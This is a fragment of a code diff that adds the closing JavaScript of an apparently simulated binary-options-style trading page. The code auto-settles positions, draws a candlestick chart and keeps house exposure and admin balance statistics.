+              else { adminBalance += p.amount; }
+              positions.splice(i, 1);
+              changed = true;
+              showMessage(`${win ? '方向正确' : '方向错误'} · 自动结算`, win ? 'info' : 'error');
+            }
+          }
+          if (changed) { balanceDisplay.textContent = fmt(balance, 2); renderPositions(); }
+        }, 600);
+
+        function updateAdminStats() {
+          if (!adminConnected) return;
+          let exp = 0, net = 0;
+          positions.forEach(p => { exp += p.amount; net -= (evalPos(p).win ? p.amount * 0.9 : -p.amount * 0.1); });
+          totalExposureEl.textContent = exp.toFixed(2);
+          houseNetPnlEl.textContent = (net >= 0 ? '+' : '') + net.toFixed(2);
+          adminBalanceEl.textContent = adminBalance.toFixed(2);
+        }
+
+        function renderAll() {
+          updatePriceHeader();
+          drawKline();
+          renderPositions();
+          updatePreview();
+          setSide('long');
+          updateStrategyUI();
+        }
+
+        window.addEventListener('resize', () => drawKline());
+        if (window.ResizeObserver) {
+          new ResizeObserver(() => drawKline()).observe(klineWrap);
+        }
+
+        bootstrapMarket();
+      }
+
+      window.addEventListener('load', () => gateInput.focus());
+    })();
+  </script>
 </body>
 </html>
